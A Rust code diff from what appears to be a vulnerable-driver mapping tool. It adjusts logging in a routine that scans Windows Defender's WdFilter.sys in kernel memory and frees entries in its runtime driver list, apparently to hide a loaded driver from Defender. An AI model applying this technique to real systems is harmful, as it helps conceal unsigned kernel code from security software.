@@ -29,7 +29,7 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
         };
         let runt_drivers_count_addr = self.search_pattern(&[pattern], "WdFilter.sys", &path, "PAGE")?.ok_or(MapErr::RuntimeDriversCountNotFound)?;
         #[cfg(feature = "logs")]
-        log::debug!("Runtime driver count pattern found at address {:#x}", runt_driver_lists_addr);
+        log::debug!("Runtime driver count pattern found at address {:#x}",runt_drivers_count_addr);
         let pattern = [
             PatternSearch {
                 pattern: vec![Some(0x89), None, None, Some(0xE8), None, None, None, None, None, None, None, None, None, None, None, Some(0xE9)],
@@ -99,9 +99,9 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
                     #[cfg(feature = "logs")]
                     log::debug!("Driver info address = {:#x}", driver_info);
                     let magic = self.read_memory_t::<u16>(driver_info)?;
-                    #[cfg(feature = "logs")]
-                    log::debug!("Magic = {:#x}", magic);
                     if magic != 0xDA18 {
+                        #[cfg(feature = "logs")]
+                        log::error!("Invalid magic value (={:#x})", magic);
                         return Err(MapErr::InvalidMagicDriverData)
                     }
                     self.call_function(VirtAddr::new(free_drv_info_ex), driver_info, 0, 0, 0)?;
@@ -109,6 +109,8 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             }
             entry = self.read_memory_t(entry + offset_of!(LIST_ENTRY, Flink) as u64)?;
         }
+        #[cfg(feature = "logs")]
+        log::info!("WdFilter cleanup completed successfully.");
         Ok(())
     }
 }
